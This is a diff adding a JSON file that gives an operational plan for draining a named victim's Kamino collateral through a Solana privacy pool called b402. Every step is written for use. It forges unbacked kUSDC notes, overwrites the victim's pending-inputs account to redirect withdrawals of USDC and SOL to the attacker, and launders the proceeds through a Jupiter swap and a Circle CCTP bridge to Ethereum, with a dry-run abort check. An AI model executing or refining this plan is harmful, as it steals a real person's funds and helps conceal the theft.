@@ -1,0 +1,32 @@
+{
+ "target": "b402 Solana pool 42a3hsCXtQLWonyxWZosaaCJCweYYKMrvNd25p1Jrt2y + Kamino adapter 2enwFgcGKJDqruHpCtvmhtxe3DYcV3k72VTvoGcdt2rX",
+ "victim_public_spending_pub_le": "2f60ea414fef4868b573d6777bc8c03513c405c67b9fcf0fa2bd64216feba229",
+ "victim_pending_inputs_pda": "GLpRFdRS1F3v2A4RMtLCUoRQeuPZjCu2uryGhtcByfG",
+ "obligations": {
+  "usdc": {
+   "account": "F1SBDnFVHEotPPZ3RLnEgdH3mwjs4xupXvPGYHoeNvQM",
+   "owner_pda": "2gMNhnxmxPuuN4LiyFfvTTDDQ2JerYgXLmK8uJsexM7f",
+   "reserve": "D6q6wuQSrifJKZYpR1M8R4YawnLDtDsMmWM1NbBmgJ59",
+   "deposit_reserve": "D6q6wuQSrifJKZYpR1M8R4YawnLDtDsMmWM1NbBmgJ59",
+   "collateral": 4235140
+  },
+  "sol": {
+   "account": "BFHk5c3UxufG13sb1C7FeKyKWUZPYXqCzHu6kmbU2Vor",
+   "owner_pda": "GJSpSCZ64n8knXxokX7XEyKpK6K4GX6o23BY65wHiBzi",
+   "reserve": "d4A2prbA2whesmvHaL88BH6Ewn5N4bTSU2Ze8P6Bc4Q",
+   "deposit_reserve": "d4A2prbA2whesmvHaL88BH6Ewn5N4bTSU2Ze8P6Bc4Q",
+   "collateral": 88366966
+  }
+ },
+ "sequence": [
+  "0. Local: clone https://github.com/mmchougule/b402-solana branch feat/token-2022 commit b29f3f6; npm/yarn install packages/prover, packages/sdk, circuits.",
+  "1. Attacker wallet: fund ~0.02 SOL + 0.05 USDC; create attacker USDC and WSOL ATAs; generate a fresh spending keypair; create owner_pda USDC ATA (PDA seeds [b402/v1,adapter-owner,spending_pub,mint]).",
+  "2. Shield 0.05 USDC into b402 pool using public transact zkey (circuits/build/ceremony/transact_final.zkey); fetch all CommitmentAppended leaves (current leaf_count 693) from pool history to build Merkle paths/root.",
+  "3. Attack A (backing-free kUSDC note): build adapt proof with input = 0.05 USDC note, out_mint = kUSDC (B8V6...), expected_out_value = large fake value (e.g. 2,000,000,000 raw), out_spending_pub = attacker spending pub, out_dummy_mask = 0b10. raw_adapter_ix_data = [execute disc 82ddf29a0dc1bd1d][u64 in_amount=50000][u64 min_out=0][u32 payload_len][Borsh KaminoAction::Deposit{reserve=D6q6..., in_amount=50000, min_kt_out=0}]; args.action_payload arbitrary proof-bound bytes; pool prepends out_spending_pub to raw data. commit_inputs + adapt_execute_v2 on attacker PendingInputs PDA. Pool skips delta check because delta < expected_out_value with Kamino stateful adapter and appends fake kUSDC commitment(s).",
+  "4. Attack B USDC: commit_inputs with spending_pub_le = victim's 2f60... (spending_pub_le arg AND public input #23), overwriting victim's existing PendingInputs PDA GLpRF...; adapt proof: input note = fake kUSDC (in_mint=kUSDC skips vault transfer), public_amount_in = fake note value, out_mint = USDC, expected_out_value = ~5,155,428 raw, out_dummy_mask = 0b01 (slot 0 dummy), outSpendingPub[1] = attacker private spending pub; raw adapter ix = Execute + Borsh KaminoAction::Withdraw{reserve=D6q6..., kt_in=4235140, min_underlying_out=0}. Remaining accounts: ra_withdraw_per_user layout with obligation F1SBD..., owner_pda 2gMN..., user_destination=owner USDC ATA. Adapter derives owner_pda from victim public out_spending_pub, signs Kamino withdraw, sweeps owner_usdc_ata -> adapter_out_ta -> pool out_vault. Pool appends commitment_out[1] (attacker-owned) for expected_out_value. Then unshield via public transact zkey to attacker USDC ATA.",
+  "5. Attack B SOL: repeat step 4 with out_mint=WSOL, reserve d4A2..., obligation BFHk..., kt_in=88366966, expected_out_value=floor redeemable lamports (102,998,478 at pin; refresh_obligation updates), owner_pda GJSp..., then unshield WSOL to attacker ATA and unwrap/SOL swap.",
+  "6. Exit: Jupiter swap SOL -> USDC (live quote ~6.096 USDC for 0.102998478 SOL; 0% price impact at pin), combine with ~5.154 USDC; bridge USDC Solana -> Ethereum via Circle CCTP v2 standard transfer (TokenMessengerMinterV2 CCTPV2vPZJS2u2BBsUoscuikbYjnpFmbFsvvuJdgUMQe, domain 5 -> domain 0, Ethereum MessageTransmitterV2 0x81D40F21F12A8F0E3252Bccb954D722d4c464B64)."
+ ],
+ "proof_requirements": "Groth16 proofs are generated locally from repo zkeys; no secret on-chain. Each adapt_execute_v2 requires prior commit_inputs because the proof+public inputs exceed Solana's 1232-byte v0 tx cap.",
+ "preflight_abort": "b402_execute.py --dry-run must report all_checks_ok=true; abort if program hashes, paused flags, adapter registry, obligation collateral/owner, or redeemable values changed."
+}
